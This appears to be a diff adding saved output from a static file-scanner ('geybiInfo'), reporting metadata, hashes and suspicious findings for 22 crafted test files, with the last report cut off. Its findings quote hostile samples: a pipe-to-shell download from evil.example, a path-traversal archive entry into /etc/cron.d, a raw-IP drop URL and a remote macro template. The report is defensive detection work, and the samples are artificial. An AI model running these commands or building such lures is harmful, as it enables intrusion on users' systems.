@@ -1,0 +1,800 @@
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/01_clean_image.png
+ Type : PNG image
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/01_clean_image.png
+  Size            : 83767 bytes (81.8 KiB)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : c7c4e08d87190ce8a6fe8e89766397d3
+  SHA-1   : 0ea8a30f2797d5523e53d5f71bd99e72f274f365
+  SHA-256 : 6d7c951ae4ccc10f66dc8d5522257d9f526e97eed3639bb289c644c2450edd7a
+  Entropy : 7.991 bits/byte
+
+-- PNG metadata --------------------------------------------------------
+  Dimensions : 200 x 150
+
+-- Suspicious findings -------------------------------------------------
+  none
+
+ Verdict : NOTHING SUSPICIOUS FOUND  (score 0/100; 0 high, 0 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/02_hidden_message_in_pixels.png
+ Type : PNG image
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/02_hidden_message_in_pixels.png
+  Size            : 83792 bytes (81.8 KiB)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : 6b403f25ce5888b7210b4ae4a914996c
+  SHA-1   : 19b37fa4dfe97ad1dd2e4f6e6c250a3a6d53cfc1
+  SHA-256 : d30a2cd8df622f98d9488bd428172dcfa83e69cbff3153153b18985f9b7dac95
+  Entropy : 7.991 bits/byte
+
+-- PNG metadata --------------------------------------------------------
+  Dimensions : 200 x 150
+
+-- Suspicious findings -------------------------------------------------
+  none
+
+ Verdict : NOTHING SUSPICIOUS FOUND  (score 0/100; 0 high, 0 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/03_encrypted_data_in_pixels.png
+ Type : PNG image
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/03_encrypted_data_in_pixels.png
+  Size            : 84965 bytes (83.0 KiB)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : ed3669592f33c9c326d043cf7a4e6a47
+  SHA-1   : a3d1a9fb2dd3421c1e905471e0e875ff5a631843
+  SHA-256 : be7c17f8e1c78c5ec5e89d25bb18e64b8d1063f57e130053e4578c154f13282a
+  Entropy : 7.991 bits/byte
+
+-- PNG metadata --------------------------------------------------------
+  Dimensions : 200 x 150
+
+-- Suspicious findings -------------------------------------------------
+  none
+
+ Verdict : NOTHING SUSPICIOUS FOUND  (score 0/100; 0 high, 0 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/04_zip_glued_after_image.png
+ Type : PNG image
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/04_zip_glued_after_image.png
+  Size            : 84029 bytes (82.1 KiB)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : f178b480da0997c56e43780baf41aea8
+  SHA-1   : d68ea1e51d06ba6736bbffe1f11c4c0dfddc495f
+  SHA-256 : 75e85f8c17f0d7d62814026fb621e709872b2a9b4a2357650939e09cd5e149ef
+  Entropy : 7.991 bits/byte
+
+-- PNG metadata --------------------------------------------------------
+  Dimensions : 200 x 150
+  Author     : Jane Example
+
+-- Suspicious findings -------------------------------------------------
+  [MEDIUM] appended-data: 174 bytes appended after the PNG end chunk (ZIP archive, entropy 4.39)
+  [MEDIUM] embedded: a ZIP archive is appended to this file (polyglot / self-extractor)
+
+ Verdict : SUSPICIOUS  (score 30/100; 0 high, 2 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/05_data_inside_image_stream.png
+ Type : PNG image
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/05_data_inside_image_stream.png
+  Size            : 83788 bytes (81.8 KiB)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : c661f9bf3bedcbd387d10c5e9d1616f7
+  SHA-1   : a086202be17770b9301e6dfc6307a29c4bb6fd00
+  SHA-256 : ae1720ee8a6d522aa79a9df562a71be703ad22b21d1b2455ceb6bf579ec92132
+  Entropy : 7.991 bits/byte
+
+-- PNG metadata --------------------------------------------------------
+  Dimensions : 200 x 150
+
+-- Suspicious findings -------------------------------------------------
+  none
+
+ Verdict : NOTHING SUSPICIOUS FOUND  (score 0/100; 0 high, 0 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/06_photo_with_gps_location.jpg
+ Type : JPEG image
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/06_photo_with_gps_location.jpg
+  Size            : 3425 bytes (3.3 KiB)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : f6d703edbf8ed6de8bd61cf2a17f2011
+  SHA-1   : f9d7e7ab40803d289c8be4367f71e2492c060f1c
+  SHA-256 : 5aadd7c1ff2a0ce155787f4019c5385b7297f0d236952135cf316b29a8c00f92
+  Entropy : 7.671 bits/byte
+
+-- JPEG metadata -------------------------------------------------------
+  Camera make  : Canon
+  Camera model : EOS 5D Mark I
+  Software     : GIMP 2.10
+  Artist       : J. Smith
+  GPS position : 44.180033, 28.636761
+  GPS map      : https://www.openstreetmap.org/?mlat=44.180033&mlon=28.636761
+  Comment      : shot for internal use only
+
+-- Suspicious findings -------------------------------------------------
+  [MEDIUM] privacy: GPS coordinates embedded in image: 44.180033, 28.636761
+  [LOW]    image: image was processed by editing/generation software: GIMP 2.10
+
+ Verdict : MINOR ANOMALIES  (score 19/100; 0 high, 1 medium, 1 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/07_text_glued_after_photo.jpg
+ Type : JPEG image
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/07_text_glued_after_photo.jpg
+  Size            : 3486 bytes (3.4 KiB)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : 19238d189a51154ea067842bda43b174
+  SHA-1   : 76629451ab93b11a5554f60f15e77089186d82c6
+  SHA-256 : 8a49f65a8f3ae539cb74ca995f40c573046c28d71e0454440fa8939bc0f18b36
+  Entropy : 7.673 bits/byte
+
+-- JPEG metadata -------------------------------------------------------
+  Camera make  : Canon
+  Camera model : EOS 5D Mark I
+  Software     : GIMP 2.10
+  Artist       : J. Smith
+  GPS position : 44.180033, 28.636761
+  GPS map      : https://www.openstreetmap.org/?mlat=44.180033&mlon=28.636761
+  Comment      : shot for internal use only
+
+-- Indicators found in content -----------------------------------------
+  urls (1):
+      http://185.220.101.7/drop.php
+  public ips (1):
+      185.220.101.7
+
+-- Suspicious findings -------------------------------------------------
+  [MEDIUM] privacy: GPS coordinates embedded in image: 44.180033, 28.636761
+  [MEDIUM] appended-data: 61 bytes appended after the JPEG end marker (text, entropy 4.57)
+  [MEDIUM] network: URL(s) pointing to a raw IP address (1): http://185.220.101.7/drop.php
+  [LOW]    image: image was processed by editing/generation software: GIMP 2.10
+
+ Verdict : SUSPICIOUS  (score 49/100; 0 high, 3 medium, 1 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/08_pdf_with_auto_javascript.pdf
+ Type : PDF document
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/08_pdf_with_auto_javascript.pdf
+  Size            : 409 bytes (409 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : c6c2783e31ecb9699f0de65ebbaa070f
+  SHA-1   : a6a59f9b7da11815f05f030d003a53cefa0b0f79
+  SHA-256 : 23e368c72948ca70ef5880617476d827e5b416ca78c03fe57966cafdda712dba
+  Entropy : 5.330 bits/byte
+
+-- PDF metadata --------------------------------------------------------
+  PDF version         : 1.7
+  Author              : Ion Popescu
+  Creator             : Microsoft Word
+  Producer            : TestGen 0.1
+  Active/notable keys : /JS×1, /OpenAction×1, /URI×1
+  Incremental updates : 1 (document was modified after first save)
+
+-- Indicators found in content -----------------------------------------
+  urls (1):
+      http://example.org/x
+
+-- Suspicious findings -------------------------------------------------
+  [HIGH]   pdf: JavaScript combined with an automatic action (/OpenAction or /AA): code runs on open
+  [HIGH]   pdf: hex-obfuscated PDF keywords used to evade scanners: /J#61vaScript
+
+ Verdict : HIGHLY SUSPICIOUS  (score 80/100; 2 high, 0 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/09_word_doc_with_macro.docm
+ Type : Office Open XML document (Word)
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/09_word_doc_with_macro.docm
+  Size            : 1235 bytes (1.2 KiB)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : 7e5a35fa3c1949805076ca13cceb27b6
+  SHA-1   : 69693f17a98d65f3185dc30c12491fc68b94dc36
+  SHA-256 : a83ee787a2b38fd0c4f368aabd9f03f81de2038dfe8c4735a0c1fc918dcfd39f
+  Entropy : 6.513 bits/byte
+
+-- Archive -------------------------------------------------------------
+  Entries           : 6
+  Uncompressed size : 792 B
+  Entry dates       : 2026-11-16 12:27:14  ..  2026-11-16 12:27:14
+  Contents          :
+      [Content_Types].xml
+      docProps/core.xml
+      docProps/app.xml
+      word/document.xml
+      word/vbaProject.bin
+      word/_rels/settings.xml.rels
+
+-- Document metadata ---------------------------------------------------
+  Author           : Maria Ionescu
+  Last modified by : admin
+  Created          : 2024-01-02T03:04:05Z
+  Application      : Microsoft Office Word
+  Company          : ACME SRL
+
+-- Indicators found in content -----------------------------------------
+  urls (1):
+      http://203.0.113.9/t.dotm
+  private ips (1):
+      203.0.113.9
+  (1 URL(s) to well-known schema/certificate/vendor hosts hidden (use --all))
+
+-- Suspicious findings -------------------------------------------------
+  [HIGH]   office: VBA macro project present with auto-run entry points: Document_Open
+  [HIGH]   office: external attachedTemplate is fetched when the document opens (remote injection): http://203.0.113.9/t.dotm
+  [MEDIUM] network: URL(s) pointing to a raw IP address (1): http://203.0.113.9/t.dotm
+
+ Verdict : HIGHLY SUSPICIOUS  (score 95/100; 2 high, 1 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/10_excel_with_hidden_sheet.xlsx
+ Type : Office Open XML document (Excel)
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/10_excel_with_hidden_sheet.xlsx
+  Size            : 501 bytes (501 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : b8378c51a59bd74d0492012c0df21bbe
+  SHA-1   : da08f66aa95d8bcadb639d9b7437511c1fd9c396
+  SHA-256 : 63f17ca40caa91902c24980c32d37a54e6f6ce0e60560074500af0085ba51383
+  Entropy : 5.610 bits/byte
+
+-- Archive -------------------------------------------------------------
+  Entries           : 3
+  Uncompressed size : 215 B
+  Entry dates       : 2026-11-16 12:27:14  ..  2026-11-16 12:27:14
+  Contents          :
+      [Content_Types].xml
+      docProps/core.xml
+      xl/workbook.xml
+
+-- Document metadata ---------------------------------------------------
+  Author : Finance Dept
+
+-- Suspicious findings -------------------------------------------------
+  [MEDIUM] office: workbook contains 'very hidden' sheets
+
+ Verdict : MINOR ANOMALIES  (score 15/100; 0 high, 1 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/11_invoice.pdf.exe
+ Type : Windows PE executable
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/11_invoice.pdf.exe
+  Size            : 452 bytes (452 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : 086e12964a43ebcfee611075041ff475
+  SHA-1   : a9365a5b1b5a66823fc27f271577e23bf8fb614d
+  SHA-256 : 125eb98216d759f06a805c31d1b8655a243313712c2b1173470b94938eb39efc
+  Entropy : 0.317 bits/byte
+
+-- PE metadata ---------------------------------------------------------
+  Format       : PE32+ EXE, x86-64
+  Compile time : 2023-11-14 22:13:20 UTC (0x6553f100)
+  Signature    : none (unsigned)
+
+-- Suspicious findings -------------------------------------------------
+  [HIGH]   filename: double extension .pdf.exe (lure name hiding an active file type)
+  [INFO]   pe: executable is not Authenticode-signed
+
+ Verdict : SUSPICIOUS  (score 40/100; 1 high, 0 medium, 0 low, 1 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/12_program_named_as_text.txt
+ Type : Windows PE executable
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/12_program_named_as_text.txt
+  Size            : 452 bytes (452 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : 086e12964a43ebcfee611075041ff475
+  SHA-1   : a9365a5b1b5a66823fc27f271577e23bf8fb614d
+  SHA-256 : 125eb98216d759f06a805c31d1b8655a243313712c2b1173470b94938eb39efc
+  Entropy : 0.317 bits/byte
+
+-- PE metadata ---------------------------------------------------------
+  Format       : PE32+ EXE, x86-64
+  Compile time : 2023-11-14 22:13:20 UTC (0x6553f100)
+  Signature    : none (unsigned)
+
+-- Suspicious findings -------------------------------------------------
+  [LOW]    type: Windows executable without an executable extension (.txt)
+  [INFO]   pe: executable is not Authenticode-signed
+
+ Verdict : MINOR ANOMALIES  (score 4/100; 0 high, 0 medium, 1 low, 1 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/13_script_named_as_image.png
+ Type : script (#!/bin/sh)
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/13_script_named_as_image.png
+  Size            : 45 bytes (45 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : b9ced45cd37a50b79943975642fce828
+  SHA-1   : e7ea3f697439a7e6cf4f5c59010429fbb9c48257
+  SHA-256 : 10f00e961bb31c43882a97ddf7a0d72ca41514df8ef42addf2bb5d5710f1fd0f
+  Entropy : 4.367 bits/byte
+
+-- Indicators found in content -----------------------------------------
+  urls (1):
+      http://evil.example/x.sh
+
+-- Suspicious findings -------------------------------------------------
+  [HIGH]   type: extension .png hides an executable script (script (#!/bin/sh))
+  [HIGH]   strings: pipe-to-shell download (1x), e.g.: curl http://evil.example/x.sh | sh
+  [MEDIUM] network: URL(s) that download executable/archive content (1): http://evil.example/x.sh
+
+ Verdict : HIGHLY SUSPICIOUS  (score 95/100; 2 high, 1 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/14_archive_with_traps.zip
+ Type : ZIP archive
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/14_archive_with_traps.zip
+  Size            : 812 bytes (812 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : d2a6488399994a56332f2658c4a5ea1a
+  SHA-1   : e3fcb6fe5e64cbb76661284432eafd249628ddb4
+  SHA-256 : 5bf97fcfa5d9b75820022966aa7719beca39e6c21e5cf0af02cd0bf5e63733e2
+  Entropy : 2.536 bits/byte
+
+-- Archive -------------------------------------------------------------
+  Entries           : 3
+  Uncompressed size : 484 B
+  Entry dates       : 2026-11-16 12:27:14  ..  2026-11-16 12:27:14
+  Contents          :
+      holiday.jpg
+      ../../etc/cron.d/x
+      readme.txt
+
+-- Suspicious findings -------------------------------------------------
+  [HIGH]   archive: entries escape the extraction directory (path traversal): ../../etc/cron.d/x
+
+ Verdict : SUSPICIOUS  (score 40/100; 1 high, 0 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/15_invisible_characters.txt
+ Type : text
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/15_invisible_characters.txt
+  Size            : 467 bytes (467 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : 9d3a3f716eafd794a2d41ca7f15f8822
+  SHA-1   : d08c5de23983570cc3353aebd3f70513c5d766db
+  SHA-256 : 891543632586db57f7ca3189f43f231e80d1ac00e35eaf964bebbc0acc8bb4ba
+  Entropy : 4.101 bits/byte
+
+-- Suspicious findings -------------------------------------------------
+  none
+
+ Verdict : NOTHING SUSPICIOUS FOUND  (score 0/100; 0 high, 0 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/16_encoded_blobs.txt
+ Type : text
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/16_encoded_blobs.txt
+  Size            : 692 bytes (692 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : 3826cefe4db21743665c316d5245b7c6
+  SHA-1   : 449c9be07b1067c7f44b4cccb23b969b3812e9f8
+  SHA-256 : 195bc5f9a6e4761cb9b1a8765a6200fd4b4711c13b9a09638dc790278392c6d8
+  Entropy : 1.474 bits/byte
+
+-- Suspicious findings -------------------------------------------------
+  [HIGH]   strings: base64-encoded Windows executable (1x), e.g.: TVoAAAAAAAAAAAAA
+
+ Verdict : SUSPICIOUS  (score 40/100; 1 high, 0 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/17_trojan_source.py
+ Type : text
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/17_trojan_source.py
+  Size            : 56 bytes (56 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : dc42ee907b82f373051f964f6e5541f3
+  SHA-1   : 92cd31116e88b84c3ac877341d9b62fdd92a056e
+  SHA-256 : 542c24dda23390062699d31a9cba43dd1a31e61b1f115b948dfadacfd0c91348
+  Entropy : 4.519 bits/byte
+
+-- Suspicious findings -------------------------------------------------
+  none
+
+ Verdict : NOTHING SUSPICIOUS FOUND  (score 0/100; 0 high, 0 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/18_whitespace_stego.txt
+ Type : text
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/18_whitespace_stego.txt
+  Size            : 750 bytes (750 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : 3f79f1bd4d721ff580493caac6c555d1
+  SHA-1   : 9744390cbe1e2f8ca0e8b921cda9527ac91e017a
+  SHA-256 : 103dd9674853705514920d9d164023125dbf37b14331a9f3ca9f674ce9f70b6e
+  Entropy : 3.648 bits/byte
+
+-- Suspicious findings -------------------------------------------------
+  none
+
+ Verdict : NOTHING SUSPICIOUS FOUND  (score 0/100; 0 high, 0 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/19_terminal_escape_tricks.txt
+ Type : text
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/19_terminal_escape_tricks.txt
+  Size            : 79 bytes (79 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : f7d57fc537db43d28184a1d652aeede9
+  SHA-1   : 6d815ac800752196e9016783fe44400fe725a491
+  SHA-256 : 80b9bae4a8c698d6495204a85336f032d6c7e22f86e34cc5ba358c4645d2272f
+  Entropy : 4.392 bits/byte
+
+-- Suspicious findings -------------------------------------------------
+  none
+
+ Verdict : NOTHING SUSPICIOUS FOUND  (score 0/100; 0 high, 0 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/20_leaked_secrets.conf
+ Type : text
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/20_leaked_secrets.conf
+  Size            : 242 bytes (242 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : af2c45cbf7eed7e2edd4aba95992eead
+  SHA-1   : f3baaa1050de420e5a5d6f9861570416492d0373
+  SHA-256 : 12c53109c038756f4b1a17bab469daccbe934faf47245b6f100962764a678dda
+  Entropy : 5.552 bits/byte
+
+-- Indicators found in content -----------------------------------------
+  urls (1):
+      https://discord.com/api/webhooks/123456/abcdef
+  private ips (1):
+      10.20.30.40
+
+-- Suspicious findings -------------------------------------------------
+  [MEDIUM] network: URL(s) to commonly abused services - shorteners, paste/file drops, tunnels, webhooks (1): https://discord.com/api/webhooks/123456/abcdef
+
+ Verdict : MINOR ANOMALIES  (score 15/100; 0 high, 1 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/21_encrypted_blob.dat
+ Type : unknown binary data
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/21_encrypted_blob.dat
+  Size            : 50000 bytes (48.8 KiB)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : 372014d0b38de6d4f26a10cc7b702a6e
+  SHA-1   : 8f516dbb589a4aea64ddc296213ce4ad82ec4233
+  SHA-256 : 84fddbedc6fd8ae7f01841a19574dd196d789fcc44857eb5ce6c19f3dbbc9907
+  Entropy : 7.997 bits/byte
+
+-- Suspicious findings -------------------------------------------------
+  [MEDIUM] type: unrecognised format with very high entropy (8.00): encrypted or packed payload
+
+ Verdict : MINOR ANOMALIES  (score 15/100; 0 high, 1 medium, 0 low, 0 info)
+ Static heuristics only - the file was not executed. Not a substitute for AV/sandbox analysis.
+
+========================================================================
+ geybiInfo 1.0.0 - suspect metadata report
+========================================================================
+ File : ./test-files/22_clean_note.txt
+ Type : text
+
+-- Filesystem ----------------------------------------------------------
+  Path            : ./test-files/22_clean_note.txt
+  Size            : 1020 bytes (1020 B)
+  Mode            : -rw-r--r-- (0644)
+  Owner           : user (1000)
+  Group           : user (1000)
+  Modified        : 2026-11-16 10:27:15 UTC
+  Accessed        : 2026-11-16 10:27:15 UTC
+  Inode changed   : 2026-11-16 10:27:15 UTC
+  Created (birth) : 2026-11-16 10:27:15 UTC
+
+-- Hashes --------------------------------------------------------------
+  MD5     : 2875ae739772ad94559c6e16277431c4
+  SHA-1   : 9fefd0957891e5503de79aa88413329dbd8da7fd
+  SHA-256 : 45e6ce7d0d68ba84466161d8bacc7eaa292012b7e326834256dd66b46cf93dd7
+  Entropy : 4.005 bits/byte
+
+-- Suspicious findings -------------------------------------------------
+  none
+
